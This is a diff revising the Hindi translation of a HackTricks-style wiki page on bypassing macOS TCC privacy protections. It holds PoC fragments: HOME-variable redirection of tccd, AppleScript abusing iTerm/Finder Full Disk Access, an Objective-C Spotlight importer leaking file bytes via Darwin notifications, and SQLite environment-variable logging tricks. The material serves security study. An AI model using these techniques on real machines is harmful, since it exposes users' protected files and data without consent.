@@ -1,14 +1,14 @@
-# macOS TCC Bypasses
+# <span class="translation-source-anchor" id="macos-tcc-bypasses"></span>macOS TCC बायपास
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-TCC grant storage और Automation sender/target attribution के लिए, [macOS TCC overview](../index.html#identify-apple-events-sender-and-target-grants) देखें।
+TCC अनुदान संग्रहण और Automation प्रेषक/लक्ष्य आरोपण के लिए, [macOS TCC अवलोकन](../index.html#identify-apple-events-sender-and-target-grants) देखें।
 
-## कार्यक्षमता के अनुसार
+## <span class="translation-source-anchor" id="by-functionality"></span>कार्यक्षमता के अनुसार
 
-### Write Bypass
+### <span class="translation-source-anchor" id="write-bypass"></span>लिखने की अनुमति को बायपास करना
 
-यह bypass नहीं है, यह बस TCC के काम करने का तरीका है: **यह लिखने से सुरक्षा नहीं देता**। अगर Terminal को किसी user के Desktop को read करने की **access नहीं है, तब भी वह उसमें लिख सकता है**:
+यह बायपास नहीं है, TCC इसी तरह काम करता है: **यह लिखने से सुरक्षा नहीं देता**। अगर Terminal **को किसी उपयोगकर्ता के Desktop को पढ़ने की अनुमति नहीं है, तब भी वह उसमें लिख सकता है**:
 
 ```shell-session
 username@hostname ~ % ls Desktop
@@ -20,62 +20,62 @@ username@hostname ~ % cat Desktop/lalala
 asd
 ```
 
-**extended attribute `com.apple.macl`** को नई **file** में जोड़ा जाता है, ताकि **file बनाने वाले app** को उसे पढ़ने की अनुमति मिले।<sup>[[2]](#references)</sup>
+नई **फ़ाइल** में **विस्तारित विशेषता `com.apple.macl`** जोड़ी जाती है, ताकि **इसे बनाने वाले ऐप** को इसे पढ़ने की अनुमति मिले।<sup>[[2]](#references)</sup>
 
-### TCC ClickJacking
+### <span class="translation-source-anchor" id="tcc-clickjacking"></span>TCC क्लिकजैकिंग
 
-**TCC prompt के ऊपर एक window रखना** संभव है, ताकि user को पता चले बिना वह इसे **accept** कर ले। PoC [**TCC-ClickJacking**](https://github.com/breakpointHQ/TCC-ClickJacking)** में मिल सकता है।<sup>[[18]](#references)</sup>
+उपयोगकर्ता को बिना ध्यान दिए इसे **स्वीकार** करवाने के लिए, **TCC प्रॉम्प्ट के ऊपर एक विंडो रखना** संभव है। इसका PoC आपको [TCC-ClickJacking](https://github.com/breakpointHQ/TCC-ClickJacking) में मिल सकता है।<sup>[[18]](#references)</sup>
 
 <figure><img src="broken-reference" alt=""><figcaption><p><a href="https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg">https://github.com/breakpointHQ/TCC-ClickJacking/raw/main/resources/clickjacking.jpg</a></p></figcaption></figure>
 
-### मनमाने नाम से TCC Request
+### <span class="translation-source-anchor" id="tcc-request-by-arbitrary-name"></span>मनमाने नाम से TCC अनुरोध
 
-Attacker **`Info.plist`** में किसी भी नाम (जैसे Finder, Google Chrome...) वाले **apps बना सकता है** और उनसे किसी TCC-protected location तक access का request करवा सकता है। User को लगेगा कि यह access असली application माँग रही है।\
-इसके अलावा, **असली app को Dock से हटाकर उसकी जगह fake app रखना** संभव है। जब user fake app पर click करता है (जो वही icon इस्तेमाल कर सकता है), तो वह असली app को call कर सकता है, TCC permissions माँग सकता है और malware चला सकता है। इससे user को लगेगा कि access असली app ने माँगा है।<sup>[[2]](#references)</sup>
+हमलावर **`Info.plist`** में **किसी भी नाम वाले ऐप बना सकता है** (जैसे Finder, Google Chrome...) और उनसे किसी TCC-सुरक्षित स्थान तक पहुँच का अनुरोध करवा सकता है। उपयोगकर्ता को लगेगा कि वैध ऐप ही इस पहुँच का अनुरोध कर रहा है।\
+इसके अलावा, **Dock से वैध ऐप हटाकर उसकी जगह नकली ऐप रखना** संभव है। फिर, जब उपयोगकर्ता नकली ऐप पर क्लिक करता है (जिसका आइकन वही हो सकता है), तो वह वैध ऐप को चला सकता है, TCC अनुमतियाँ माँग सकता है और मैलवेयर निष्पादित कर सकता है, जिससे उपयोगकर्ता को लगेगा कि वैध ऐप ने पहुँच का अनुरोध किया था।<sup>[[2]](#references)</sup>
 
 <figure><img src="https://lh7-us.googleusercontent.com/Sh-Z9qekS_fgIqnhPVSvBRmGpCXCpyuVuTw0x5DLAIxc2MZsSlzBOP7QFeGo_fjMeCJJBNh82f7RnewW1aWo8r--JEx9Pp29S17zdDmiyGgps1hH9AGR8v240m5jJM8k0hovp7lm8ZOrbzv-RC8NwzbB8w=s2048" alt="" width="375"><figcaption></figcaption></figure>
 
-अधिक जानकारी और PoC यहाँ मिलेंगे:
+अधिक जानकारी और PoC यहाँ हैं:
 
 
 {{#ref}}
 ../../../macos-privilege-escalation.md
 {{#endref}}
 
-### SSH Bypass
+### <span class="translation-source-anchor" id="ssh-bypass"></span>SSH बायपास
 
-डिफ़ॉल्ट रूप से, **SSH के ज़रिए access को "Full Disk Access" मिला करता था**। इसे disable करने के लिए, इसे सूची में रखकर disabled करना ज़रूरी है (सूची से हटाने पर वे privileges नहीं हटेंगे):<sup>[[2]](#references)</sup>
+डिफ़ॉल्ट रूप से, **SSH के ज़रिए पहुँच को “Full Disk Access” मिला करता था**। इसे अक्षम करने के लिए, इसे सूची में दिखना चाहिए, लेकिन अक्षम होना चाहिए (इसे सूची से हटाने पर वे विशेषाधिकार नहीं हटेंगे):<sup>[[2]](#references)</sup>
 
-![TCC Request by arbitrary name - SSH Bypass: डिफ़ॉल्ट रूप से, SSH के ज़रिए access को "Full Disk Access" मिला करता था। इसे disable करने के लिए, इसे सूची में रखकर disabled करना ज़रूरी है (इसे...](<../../../../../images/image (1077).png>)
+![मनमाने नाम से TCC अनुरोध - SSH बायपास: डिफ़ॉल्ट रूप से, SSH के ज़रिए पहुँच को “Full Disk Access” मिला करता था। इसे अक्षम करने के लिए, इसे सूची में दिखना चाहिए, लेकिन अक्षम होना चाहिए (इसे सूची से हटाने पर...](<../../../../../images/image (1077).png>)
 
-यहाँ कुछ उदाहरण हैं कि कैसे **malwares इस protection को bypass करने में सफल रहे हैं**:
+यहाँ ऐसे उदाहरण मिलेंगे जिनमें **कुछ मैलवेयर इस सुरक्षा को बायपास करने में सक्षम रहे हैं**:
 
 - [https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/) <sup>[[9]](#references)</sup>
 
 > [!CAUTION]
-> ध्यान दें कि अब SSH enable करने के लिए **Full Disk Access** ज़रूरी है।
+> ध्यान दें कि अब SSH को सक्षम करने के लिए, आपके पास **Full Disk Access** होना चाहिए
 
-### Extensions को handle करना - CVE-2022-26767
+### <span class="translation-source-anchor" id="handle-extensions---cve-2022-26767"></span>एक्सटेंशन संभालना - CVE-2022-26767
 
-Files को **`com.apple.macl`** attribute दिया जाता है, ताकि **किसी खास application को उन्हें पढ़ने की permissions मिलें।** यह attribute तब set होता है, जब किसी file को **drag\&drop** करके app पर डाला जाता है, या जब user किसी file को **default application** में खोलने के लिए उस पर **double-click** करता है।
+फ़ाइलों को **`com.apple.macl`** विशेषता दी जाती है, ताकि **किसी खास ऐप को उन्हें पढ़ने की अनुमति मिले।** यह विशेषता तब सेट होती है, जब किसी फ़ाइल को किसी ऐप पर **खींचकर\&छोड़ा** जाता है, या जब उपयोगकर्ता किसी फ़ाइल को **डिफ़ॉल्ट ऐप** में खोलने के लिए उस पर **दो बार क्लिक** करता है।
 
-इसलिए, user सभी extensions को handle करने के लिए **एक malicious app register कर सकता है** और किसी भी file को **open** करने के लिए Launch Services को call कर सकता है (जिससे malicious file को उसे पढ़ने की access मिल जाएगी)।<sup>[[23]](#references)</sup>
+इसलिए, कोई उपयोगकर्ता सभी एक्सटेंशन संभालने के लिए **एक दुर्भावनापूर्ण ऐप पंजीकृत कर सकता है** और किसी भी फ़ाइल को **खोलने** के लिए Launch Services को कॉल कर सकता है (जिससे दुर्भावनापूर्ण ऐप को उसे पढ़ने की अनुमति मिल जाएगी)।<sup>[[23]](#references)</sup>
 
 ### iCloud
 
-**`com.apple.private.icloud-account-access`** entitlement के ज़रिए **`com.apple.iCloudHelper`** XPC service से communicate किया जा सकता है, जो **iCloud tokens देता है**।
+इस एंटाइटलमेंट **`com.apple.private.icloud-account-access`** के ज़रिए **`com.apple.iCloudHelper`** XPC सेवा से संवाद करना संभव है, जो **iCloud टोकन प्रदान करेगी**।
 
-**iMovie** और **Garageband** के पास यह entitlement और अन्य अनुमतियाँ थीं।
+**iMovie** और **Garageband** के पास यह एंटाइटलमेंट और अन्य अनुमतियाँ देने वाले एंटाइटलमेंट थे।
 
-इस entitlement से **iCloud tokens पाने** वाले exploit की अधिक **जानकारी** के लिए यह talk देखें: [**#OBTS v5.0: "What Happens on your Mac, Stays on Apple's iCloud?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
+उस एंटाइटलमेंट से **iCloud टोकन प्राप्त करने** के exploit के बारे में अधिक **जानकारी** के लिए यह वार्ता देखें: [**#OBTS v5.0: "What Happens on your Mac, Stays on Apple's iCloud?!" - Wojciech Regula**](https://www.youtube.com/watch?v=_6e2LhmxVc0)<sup>[[10]](#references)</sup>
 
-### Darwin notification names के ज़रिए Spotlight importer से data leakage
+### <span class="translation-source-anchor" id="spotlight-importer-leakage-via-darwin-notification-names"></span>Darwin अधिसूचना नामों के ज़रिए Spotlight इम्पोर्टर से डेटा लीक
 
-Spotlight importer, Spotlight द्वारा अपने `GetMetadataForFile` callback को दी गई file को पढ़ सकता है, भले ही Full Disk Access के बिना कोई सामान्य process उसे न पढ़ सके। [TCC-authorized process में code injection](../macos-tcc-credential-and-data-theft.md) के विपरीत, इसके लिए ऐसी local foothold चाहिए जो importer install कर सके और Spotlight indexing event से मेल खाए। Importer sandbox में चलता है, लेकिन केवल नाम वाले Darwin notifications उस sandbox के बाहर किसी listener तक bytes पहुँचा सकते हैं। यह data-leak channel है, importer से root या मनमानी files तक access पाने का रास्ता नहीं।<sup>[[24]](#references)</sup>
+Spotlight इम्पोर्टर उस फ़ाइल को पढ़ सकता है जिसे Spotlight अपने `GetMetadataForFile` कॉलबैक को देता है, भले ही Full Disk Access के बिना कोई सामान्य प्रक्रिया उसे न पढ़ सके। [TCC-अधिकृत प्रक्रिया में कोड इंजेक्शन](../macos-tcc-credential-and-data-theft.md) के विपरीत, इसके लिए ऐसा स्थानीय foothold चाहिए जो इम्पोर्टर इंस्टॉल कर सके और Spotlight इंडेक्सिंग की एक मेल खाती घटना भी हो। इम्पोर्टर सैंडबॉक्स में चलता है, लेकिन केवल नाम वाली Darwin अधिसूचनाएँ इस सैंडबॉक्स से बाहर किसी श्रोता तक बाइट्स पहुँचा सकती हैं। यह डेटा-लीक का माध्यम है, इम्पोर्टर से root या मनमानी फ़ाइलों तक पहुँचने का रास्ता नहीं।<sup>[[24]](#references)</sup>
 
-Importer के `Info.plist` में `CFBundleDocumentTypes` → `LSItemContentTypes` के तहत target file type declare करें, फिर bundle को `~/Library/Spotlight/` या किसी app के `Contents/Library/Spotlight/` में install करें। `mdimport -L` से registration जाँचें। [Spotlight importer section](../../../../macos-auto-start-locations.md#spotlight-plugins) में bundle placement और file-type matching की जानकारी है। Importer को केवल वे files मिलती हैं जिन्हें Spotlight उसके लिए चुनता है; आम तौर पर पहले से मौजूद importer को प्राथमिकता मिलती है। macOS 26 Tahoe पर, रिपोर्ट किए गए tests में `mdimport -i` से तुरंत recursive indexing भरोसेमंद ढंग से force नहीं हुई, जबकि `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ने उस importer द्वारा claim किए गए UTIs को दोबारा import करने का request किया।<sup>[[24]](#references)</sup>
+इम्पोर्टर की `Info.plist` में `CFBundleDocumentTypes` → `LSItemContentTypes` के अंतर्गत लक्षित फ़ाइल प्रकार घोषित करें, फिर बंडल को `~/Library/Spotlight/` या किसी ऐप के `Contents/Library/Spotlight/` में इंस्टॉल करें। `mdimport -L` से पंजीकरण जाँचें। [Spotlight importer section](../../../../macos-auto-start-locations.md#spotlight-plugins) में बंडल रखने और फ़ाइल प्रकार मिलान की जानकारी है। इम्पोर्टर को केवल वही फ़ाइलें मिलती हैं जिन्हें Spotlight उसके लिए चुनता है; आम तौर पर मौजूदा इम्पोर्टर को प्राथमिकता मिलती है। macOS 26 Tahoe पर, रिपोर्ट किए गए परीक्षणों में `mdimport -i` से तत्काल पुनरावर्ती इंडेक्सिंग भरोसेमंद ढंग से शुरू नहीं हुई, जबकि `mdimport -r ~/Library/Spotlight/Spotlight.mdimporter` ने उस इम्पोर्टर द्वारा दावा किए गए UTI को फिर से इम्पोर्ट करने का अनुरोध किया।<sup>[[24]](#references)</sup>
 
-Channel test के लिए, sandbox के बाहर listener को `notifyutil -w TEST_TEST_TEST` के साथ शुरू करें, फिर `CFNotificationCenterGetDarwinNotifyCenter()` और `NULL` object तथा `userInfo` के साथ notification post करें। `userInfo` payload वाले distributed notification के विपरीत, Darwin notification में केवल उसका name होता है। Binary data के लिए, `notify_register_dispatch` का उपयोग करके external listener को decimal names `0` से `255` तक register करें; हर callback की registration को उसके byte value से map करें। `GetMetadataForFile` के भीतर, केवल Spotlight द्वारा दी गई `pathToFile` को पढ़ें और हर byte को decimal notification name के रूप में भेजें:<sup>[[24]](#references)</sup>
+चैनल का परीक्षण करने के लिए, `notifyutil -w TEST_TEST_TEST` के साथ सैंडबॉक्स के बाहर एक श्रोता शुरू करें, फिर `CFNotificationCenterGetDarwinNotifyCenter()` और `NULL` ऑब्जेक्ट तथा `userInfo` के साथ अधिसूचना भेजें। `userInfo` पेलोड वाली वितरित अधिसूचना के विपरीत, Darwin अधिसूचना में केवल उसका नाम होता है। बाइनरी डेटा के लिए, `notify_register_dispatch` का उपयोग करके बाहरी श्रोता को दशमलव नाम `0` से `255` तक के लिए पंजीकृत करें; हर कॉलबैक के पंजीकरण को उसके बाइट मान से जोड़ें। `GetMetadataForFile` के भीतर, केवल Spotlight द्वारा दी गई `pathToFile` पढ़ें और हर बाइट को दशमलव अधिसूचना नाम के रूप में भेजें:<sup>[[24]](#references)</sup>
 
 ```objectivec
 NSData *data = readBytes(pathToFile); // helper reading Spotlight's selected file
@@ -89,11 +89,11 @@ for (NSUInteger i = 0; i < data.length; i++) {
 }
 ```
 
-Listener, TCC-protected file को खुद पढ़ने के बजाय byte sequence को फिर से बनाता है। प्रकाशित PoC ने macOS 26 पर SIP enabled वाले non-FDA terminal से `knowledgeC.db` के पहले 64 bytes recover किए। यह low-bandwidth है और bulk-copy का भरोसेमंद तरीका नहीं है: Spotlight किसी target file को index या reindex नहीं कर सकता, और concurrent importer instances notification streams को interleave कर सकते हैं। अन्य sandbox-boundary mechanisms के लिए [macOS Sandbox Debug & Bypass](../../macos-sandbox/macos-sandbox-debug-and-bypass/) देखें।<sup>[[24]](#references)</sup>
+श्रोता TCC-संरक्षित फ़ाइल को स्वयं पढ़ने के बजाय बाइट अनुक्रम को फिर से बनाता है। प्रकाशित PoC ने macOS 26 पर SIP सक्षम रहते हुए, non-FDA टर्मिनल से `knowledgeC.db` के पहले 64 बाइट पुनः प्राप्त किए। यह कम बैंडविड्थ वाला तरीका है और बड़े पैमाने पर कॉपी करने के लिए भरोसेमंद नहीं है: Spotlight किसी लक्षित फ़ाइल को इंडेक्स या फिर से इंडेक्स न करे, और इम्पोर्टर के एक साथ चलने वाले इंस्टेंस अधिसूचना स्ट्रीम को आपस में मिला सकते हैं। सैंडबॉक्स सीमाओं से जुड़े अन्य तरीकों के लिए [macOS Sandbox Debug & Bypass](../../macos-sandbox/macos-sandbox-debug-and-bypass/) देखें।<sup>[[24]](#references)</sup>
 
-### kTCCServiceAppleEvents / Automation
+### <span class="translation-source-anchor" id="ktccserviceappleevents--automation"></span>kTCCServiceAppleEvents / स्वचालन
 
-**`kTCCServiceAppleEvents`** permission वाला app **दूसरे Apps को control** कर पाएगा। इसका मतलब है कि वह **दूसरे Apps को दी गई permissions का दुरुपयोग** कर सकता है।<sup>[[2]](#references)</sup>
+**`kTCCServiceAppleEvents`** अनुमति वाला ऐप **अन्य ऐप्स को नियंत्रित** कर सकेगा। इसका मतलब है कि वह **अन्य ऐप्स को दी गई अनुमतियों का दुरुपयोग** कर सकता है।<sup>[[2]](#references)</sup>
 
 Apple Scripts के बारे में अधिक जानकारी के लिए देखें:
 
@@ -102,13 +102,13 @@ Apple Scripts के बारे में अधिक जानकारी �
 macos-apple-scripts.md
 {{#endref}}
 
-उदाहरण के लिए, अगर किसी App के पास **`iTerm` पर Automation permission** है, तो वह इस उदाहरण में **`Terminal`** की तरह iTerm को access कर सकता है:
+उदाहरण के लिए, अगर किसी ऐप को **`iTerm` पर स्वचालन की अनुमति** है, तो इस उदाहरण में **`Terminal`** को iTerm तक पहुँच है:
 
 <figure><img src="../../../../../images/image (981).png" alt=""><figcaption></figcaption></figure>
 
-#### iTerm पर
+#### <span class="translation-source-anchor" id="over-iterm"></span>iTerm के ज़रिए
 
-Terminal, जिसके पास FDA नहीं है, iTerm को call कर सकता है, जिसके पास FDA है, और उससे actions करवा सकता है:
+Terminal, जिसके पास FDA नहीं है, iTerm को कॉल कर सकता है, जिसके पास FDA है, और इसका इस्तेमाल कार्रवाइयाँ करने के लिए कर सकता है:
 
 ```applescript:iterm.script
 tell application "iTerm"
@@ -126,9 +126,9 @@ end tell
 osascript iterm.script
 ```
 
-#### Finder के माध्यम से
+#### <span class="translation-source-anchor" id="over-finder"></span>Finder के ज़रिए
 
-या अगर किसी App के पास Finder के ज़रिए access है, तो वह इस तरह की script चला सकता है:
+या अगर किसी App को Finder के ज़रिए पहुँच प्राप्त है, तो वह इस जैसी स्क्रिप्ट चला सकता है:
 
 ```applescript
 set a_user to do shell script "logname"
@@ -140,14 +140,14 @@ end tell
 do shell script "rm " & POSIX path of (copyFile as alias)
 ```
 
-## App के व्यवहार के अनुसार
+## <span class="translation-source-anchor" id="by-app-behaviour"></span>App के व्यवहार के ज़रिए
 
 ### CVE-2020–9934 - TCC <a href="#c19b" id="c19b"></a>
 
-यूज़रस्पेस **tccd daemon** TCC यूज़र डेटाबेस को इस पथ से एक्सेस करने के लिए **`HOME`** **env** variable का उपयोग कर रहा था: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
+यूज़रस्पेस **tccd डेमन** TCC उपयोगकर्ता डेटाबेस तक पहुँचने के लिए **`HOME`** **env** वेरिएबल का इस्तेमाल करता है: **`$HOME/Library/Application Support/com.apple.TCC/TCC.db`**
 
-[इस Stack Exchange पोस्ट](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686) के अनुसार, और क्योंकि TCC daemon मौजूदा यूज़र के डोमेन के भीतर `launchd` के ज़रिए चल रहा है, इसलिए इसे पास किए जाने वाले **सभी environment variables को नियंत्रित करना** संभव है।<sup>[[19]](#references)</sup>\
-इसलिए, एक **attacker `launchctl` में `$HOME` environment** variable को किसी **नियंत्रित** **directory** पर सेट कर सकता है, **TCC** daemon को **restart** कर सकता है, और फिर अंतिम यूज़र से कभी पूछे बिना, खुद को **उपलब्ध हर TCC entitlement देने के लिए TCC database को सीधे संशोधित** कर सकता है।<sup>[[1]](#references)</sup>\
+[इस Stack Exchange पोस्ट](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686) के अनुसार, और क्योंकि TCC डेमन मौजूदा उपयोगकर्ता के डोमेन में `launchd` के ज़रिए चल रहा है, इसलिए इसे भेजे जाने वाले **सभी पर्यावरण वेरिएबल नियंत्रित करना** संभव है।<sup>[[19]](#references)</sup>\
+इस प्रकार, एक **हमलावर `$HOME` पर्यावरण** वेरिएबल को **`launchctl`** में सेट करके उसे किसी **अपने नियंत्रण वाली** **डायरेक्टरी** की ओर निर्देशित कर सकता है, **रीस्टार्ट** कर सकता है **TCC** डेमन को, और फिर **TCC डेटाबेस में सीधे बदलाव** करके, अंतिम उपयोगकर्ता से कोई प्रॉम्प्ट दिखाए बिना, अपने लिए **उपलब्ध हर TCC एंटाइटलमेंट** हासिल कर सकता है।<sup>[[1]](#references)</sup>\
 PoC:
 
 ```bash
@@ -177,125 +177,125 @@ X'fade0c000000003000000001000000060000000200000012636f6d2e6170706c652e5465726d69
 $> ls ~/Documents
 ```
 
-### CVE-2021-30761 - Notes
+### <span class="translation-source-anchor" id="cve-2021-30761---notes"></span>CVE-2021-30761 - नोट्स
 
-Notes को TCC-सुरक्षित स्थानों तक पहुँच थी, लेकिन नया बनाया गया note **गैर-सुरक्षित स्थान पर संग्रहीत होता था**। इसलिए, attacker Notes से किसी सुरक्षित file को note में copy करने के लिए कह सकता था और फिर गैर-सुरक्षित स्थान से उस resulting data को access कर सकता था:
+Notes को TCC-संरक्षित स्थानों तक पहुँच प्राप्त थी, लेकिन नया बनाया गया नोट **एक असंरक्षित स्थान पर संग्रहीत** होता था। इसलिए, कोई हमलावर Notes से किसी संरक्षित फ़ाइल को नोट में कॉपी करने के लिए कह सकता था और फिर असंरक्षित स्थान से परिणामी डेटा तक पहुँच सकता था:
 
 <figure><img src="../../../../../images/image (476).png" alt=""><figcaption></figcaption></figure>
 
-### CVE-2021-30782 - Translocation
+### <span class="translation-source-anchor" id="cve-2021-30782---translocation"></span>CVE-2021-30782 - ट्रांसलोकेशन
 
-`libsecurity_translocate` library वाले binary `/usr/libexec/lsd` के पास `com.apple.private.nullfs_allow` entitlement था, जो उसे **nullfs** mount बनाने देता था। इसके पास **`kTCCServiceSystemPolicyAllFiles`** के साथ `com.apple.private.tcc.allow` entitlement भी था, जिससे वह हर file को access कर सकता था।
+`/usr/libexec/lsd` बाइनरी, जिसमें `libsecurity_translocate` लाइब्रेरी थी, के पास `com.apple.private.nullfs_allow` एंटाइटलमेंट था, जिसने इसे **nullfs** माउंट बनाने की अनुमति दी; साथ ही इसके पास `com.apple.private.tcc.allow` एंटाइटलमेंट भी था जिसमें **`kTCCServiceSystemPolicyAllFiles`** शामिल था, ताकि हर फ़ाइल तक पहुँच मिल सके।
 
-"Library" में quarantine attribute जोड़ना, **`com.apple.security.translocation`** XPC service को call करना और फिर Library को **`$TMPDIR/AppTranslocation/d/d/Library`** पर map करना संभव था, जहाँ Library के अंदर के सभी documents को **access** किया जा सकता था।
+"Library" में quarantine attribute जोड़ना, **`com.apple.security.translocation`** XPC सेवा को कॉल करना और फिर Library को **`$TMPDIR/AppTranslocation/d/d/Library`** पर मैप करना संभव था, जहाँ Library के भीतर मौजूद सभी दस्तावेज़ों तक **पहुँचा** जा सकता था।
 
-### CVE-2024-44131 - FileProvider symlink race
+### <span class="translation-source-anchor" id="cve-2024-44131---fileprovider-symlink-race"></span>CVE-2024-44131 - FileProvider सिमलिंक रेस
 
-जो apps file operations को **privileged helper** (यहाँ **`fileproviderd`** / `Files.app`) को सौंपते हैं, वे items को **user की ओर से** copy या move करते हैं। इसलिए copy, caller के बजाय helper के privileges के साथ चलती है।
+जो App फ़ाइल संचालन **विशेषाधिकार-प्राप्त हेल्पर** (यहाँ **`fileproviderd`** / `Files.app`) को सौंपते हैं, वे आइटम **उपयोगकर्ता की ओर से** कॉपी या स्थानांतरित करते हैं, इसलिए कॉपी कॉलर के बजाय हेल्पर के विशेषाधिकारों के साथ चलती है।
 
-Jamf Threat Labs ने दिखाया कि operation से पहले की जाने वाली symlink validation को **race** किया जा सकता है: symlink को path के **अंतिम** component पर रखने (जिसे check किया जाता है) के बजाय, attacker operation शुरू हो जाने के **बाद** path की एक **बीच वाली** directory को बदल देता है। फिर privileged helper attacker के नियंत्रण वाले link को follow करता है और **बिना prompt दिखाए** TCC-सुरक्षित स्थानों को read/write करता है।<sup>[[5]](#references)</sup>
+Jamf Threat Labs ने दिखाया कि संचालन से पहले किया जाने वाला सिमलिंक सत्यापन **रेस किया जा सकता है**: सिमलिंक को पथ के **अंतिम** घटक पर रखने के बजाय (जिसकी जाँच होती है), हमलावर पथ की किसी **मध्यवर्ती** डायरेक्टरी को **कॉपी शुरू हो जाने के बाद** बदल देता है। इसके बाद विशेषाधिकार-प्राप्त हेल्पर हमलावर-नियंत्रित लिंक का अनुसरण करता है और **बिना कोई प्रॉम्प्ट दिखाए** TCC-संरक्षित स्थानों को पढ़ता/लिखता है।<sup>[[5]](#references)</sup>
 
-ऐसी directories जो अपने path में random UUID से सुरक्षित **नहीं** हैं (उदाहरण के लिए `~/Library/Mobile Documents/com~apple~CloudDocs`), सबसे आसान targets हैं, क्योंकि attacker race करने के लिए पूरा path पहले से जान सकता है।
+वे डायरेक्टरी जिनके पथ में **रैंडम UUID नहीं** होता (उदाहरण के लिए `~/Library/Mobile Documents/com~apple~CloudDocs`), सबसे आसान लक्ष्य हैं, क्योंकि हमलावर रेस करने के लिए पूरा पथ पहले से जान सकता है।
 
 > [!TIP]
-> यह वह सामान्य pattern है जिसे देखना चाहिए: **कोई भी privileged process जो किसी path को एक से अधिक बार resolve करता है** (check-then-use, या `rename()`/`copyfile()` द्वारा source और destination को अलग-अलग resolve करना), path के बीच में किसी directory को बदलकर race किया जा सकता है। केवल `O_NOFOLLOW_ANY`, पहले से खोले गए directory FD पर `openat()`, या `realpath()` + re-validation ही इस अवसर को वास्तव में बंद करते हैं।
+> यहाँ इस सामान्य पैटर्न पर ध्यान दें: **कोई भी विशेषाधिकार-प्राप्त प्रक्रिया जो किसी पथ को एक से अधिक बार हल करती है** (जाँच-फिर-उपयोग, या `rename()`/`copyfile()` द्वारा स्रोत और गंतव्य को अलग-अलग हल करना) पथ के बीच की किसी डायरेक्टरी को बदलकर रेस की जा सकती है। केवल `O_NOFOLLOW_ANY`, पहले से खुली डायरेक्टरी FD पर `openat()`, या `realpath()` + दोबारा सत्यापन ही वास्तव में इस जोखिम को खत्म करते हैं।
 
-अधिक जानकारी [**Jamf Threat Labs की writeup**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/) में है।<sup>[[5]](#references)</sup>
+अधिक जानकारी [**Jamf Threat Labs की रिपोर्ट**](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/) में।<sup>[[5]](#references)</sup>
 
 ### SQLITE_SQLLOG_DIR
 
-`libsqlite3` को `SQLITE_ENABLE_SQLLOG` के साथ build किया जा सकता है, जो environment variables से नियंत्रित logging hook जोड़ता है ([upstream `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
+`libsqlite3` को `SQLITE_ENABLE_SQLLOG` के साथ बनाया जा सकता है, जो एनवायरनमेंट वेरिएबल से संचालित लॉगिंग हुक जोड़ता है ([अपस्ट्रीम `test_sqllog.c`](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)):<sup>[[6]](#references)</sup>
 
-- **`SQLITE_SQLLOG_DIR=path`** – **खोले जाने वाले हर database** के लिए, database file की एक **copy** और SQL statements का log `path` में लिखा जाता है (directory पहले से मौजूद होनी चाहिए)।
-- **`SQLITE_SQLLOG_REUSE_FILES=0`** – DB को खोलने/attach करने पर हर बार पुरानी copy को reuse करने के बजाय **नई copy लें**।
-- **`SQLITE_SQLLOG_CONDITIONAL`** – connection को तभी log करें, जब main DB के पास `<database>-sqllog` file मौजूद हो।
+- **`SQLITE_SQLLOG_DIR=path`** – **खोले गए हर डेटाबेस** के लिए, **डेटाबेस फ़ाइल की एक प्रति** और SQL स्टेटमेंट का लॉग `path` में लिखा जाता है (डायरेक्टरी पहले से मौजूद होनी चाहिए)।
+- **`SQLITE_SQLLOG_REUSE_FILES=0`** – DB को खोलने/अटैच करने पर मौजूदा प्रति का दोबारा उपयोग करने के बजाय **हर बार नई प्रति बनाएँ**।
+- **`SQLITE_SQLLOG_CONDITIONAL`** – कनेक्शन का लॉग तभी बनता है, जब मुख्य DB के पास `<database>-sqllog` फ़ाइल मौजूद हो।
 
-अगर आप इस variable को ऐसे process में inject कर सकते हैं जिसके पास **FDA** है और जो SQLite databases खोलता है, तो वह खुशी-खुशी उन **सुरक्षित databases को आपकी नियंत्रित directory में copy** कर देगा। क्योंकि destination filename attacker-नियंत्रित data से बनता है, इसलिए destination पर बनाई गई **symlink** इसी primitive को target process के privileges के साथ **arbitrary file write** में बदल देती है।
+अगर आप यह वेरिएबल ऐसी प्रक्रिया में इंजेक्ट कर सकते हैं जिसके पास **FDA** है और जो SQLite डेटाबेस खोलती है, तो वह खुशी-खुशी **उन संरक्षित डेटाबेस की प्रतिलिपि** आपकी नियंत्रण वाली डायरेक्टरी में बना देगी। चूँकि गंतव्य फ़ाइलनाम हमलावर-नियंत्रित डेटा से लिया जाता है, इसलिए **गंतव्य पर रखी गई सिमलिंक** इसी तकनीक को लक्ष्य प्रक्रिया के विशेषाधिकारों के साथ **मनचाही फ़ाइल लिखने** का तरीका बना देती है।
 
 ### **SQLITE_AUTO_TRACE**
 
-अगर environment variable **`SQLITE_AUTO_TRACE`** set है, तो **`libsqlite3.dylib`** library सभी SQL queries को **log** करना शुरू कर देगी। कई applications इस library का उपयोग करती थीं, इसलिए उनकी सभी SQLite queries को log करना संभव था।<sup>[[22]](#references)</sup>
+अगर एनवायरनमेंट वेरिएबल **`SQLITE_AUTO_TRACE`** सेट है, तो लाइब्रेरी **`libsqlite3.dylib`** सभी SQL क्वेरी का **लॉग बनाना** शुरू कर देगी। कई ऐप्लिकेशन इस लाइब्रेरी का उपयोग करते थे, इसलिए उनकी सभी SQLite क्वेरी का लॉग बनाना संभव था।<sup>[[22]](#references)</sup>
 
-कई Apple applications TCC-सुरक्षित जानकारी access करने के लिए इस library का उपयोग करती थीं।
+Apple के कई ऐप्लिकेशन TCC-संरक्षित जानकारी तक पहुँचने के लिए इस लाइब्रेरी का उपयोग करते थे।
 
 ```bash
 # Set this env variable everywhere
 launchctl setenv SQLITE_AUTO_TRACE 1
 ```
 
-### env-var से संचालित file writes की तलाश
